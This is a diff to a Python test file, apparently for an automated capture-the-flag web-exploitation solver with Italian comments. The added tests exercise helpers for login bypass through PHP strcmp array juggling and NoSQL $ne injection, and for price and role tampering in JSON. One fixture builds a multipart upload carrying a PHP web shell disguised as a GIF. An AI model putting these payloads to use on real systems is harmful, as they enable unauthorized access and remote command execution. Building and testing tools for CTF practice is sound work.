@@ -5,7 +5,7 @@ import base64
 import importlib.util
 from importlib.machinery import SourceFileLoader
 
-_loader = SourceFileLoader("cysecmod", "./cysec")
+_loader = SourceFileLoader("cysecmod", "./solver")
 _spec = importlib.util.spec_from_loader("cysecmod", _loader)
 m = importlib.util.module_from_spec(_spec)
 _loader.exec_module(m)
@@ -114,6 +114,76 @@ def test_tamper_json():
     assert cart["flag"]["price"] == 1 and cart["flag"]["qty"] == 1  # meme shop (>0)
     assert m._tamper_json({"saldo": 10})["saldo"] == 999999          # ricco
     assert m._tamper_json({"role": "user"})["role"] == "admin"
+
+
+def test_juggle_variants():
+    form = {"action": "/i.php", "method": "POST",
+            "fields": [("password", "password", ""), ("login", "submit", "Go"),
+                       ("csrf", "hidden", "tok")]}
+    vs = m._juggle_variants(form)
+    assert {"password[]": "x", "login": "Go", "csrf": "tok"} in vs   # PHP strcmp
+    assert any("password[$ne]" in d for d in vs)                     # NoSQL $ne
+
+
+def test_candidate_values():
+    pages = [{"body": "<select name=how><option value=now>now</option>"
+                      "<option value=please>please</option></select>"
+                      "case 'pretty please': echo $FLAG;"}]
+    c = m._candidate_values(pages)
+    assert "pretty please" in c                     # frase da switch
+    assert "now" in c and "please" in c             # valori delle option
+    assert c.index("pretty please") < c.index("now")  # le frasi vengono prima
+
+
+def test_assemble_flag():
+    # pezzi sparsi nella pagina (Sito vuoto) -> ricomposti
+    assert m._assemble_flag(["flag{you_", "can_t_see_me_", "in_the_browser}"]) == \
+        "flag{you_can_t_see_me_in_the_browser}"
+    assert m._assemble_flag(["ciao", "mondo"]) is None          # niente inizio flag{
+    assert m._assemble_flag([]) is None
+
+
+def test_multipart_builds_file_part():
+    body, bnd = m._multipart({"submit": "Upload"}, "file", "s.php",
+                             b'<?php system($_GET["c"]);?>', "image/gif")
+    assert ("boundary" not in bnd) and bnd in body.decode("latin1")
+    assert b'name="file"; filename="s.php"' in body
+    assert b'name="submit"' in body and body.rstrip().endswith(b"--")
+
+
+def test_harden_records_to_script():
+    m.TRACE.clear()
+    k = list(m.HARDEN)[0]
+    m._harden_show([k])
+    n1 = len(m.TRACE)
+    assert n1 == len(m.HARDEN[k]) and all(cmd for _, cmd in m.TRACE)
+    m._harden_show([k])                       # ri-mostra: niente duplicati nello script
+    assert len(m.TRACE) == n1
+    m.TRACE.clear()
+
+
+def test_js_endpoints_finds_ajax():
+    """Scopre l'endpoint nascosto nel JS (es. TIMP: $.post('/handler.php',{cmd})."""
+    js = """Terminal.prototype.handleCmd = function () {
+        $.post('/handler.php', { cmd: cmdVal }, function (response) {});
+    };"""
+    params, forms = {}, []
+    m._js_endpoints(js, "http://x.test/", "x.test", params, forms)
+    acts = [(f["action"], [n for n, _, _ in f["fields"]]) for f in forms]
+    assert ("http://x.test/handler.php", ["cmd"]) in acts
+
+
+def test_guided_try_reports_flag():
+    """Il guidato esegue il 'run' della pista e, se trova la flag, la annuncia."""
+    import io, contextlib
+    alt = {"t": "x", "term": ["a"], "chrome": ["b"],
+           "run": lambda got: got.add("flag{guided_ok}")}
+    buf = io.StringIO()
+    with contextlib.redirect_stdout(buf):
+        m._guided_try(1, alt)
+    out = buf.getvalue()
+    assert "flag{guided_ok}" in out and "FLAG TROVATA" in out
+    assert not m.LIVE and not m.VERBOSE          # i flag live vengono ripristinati
 
 
 if __name__ == "__main__":
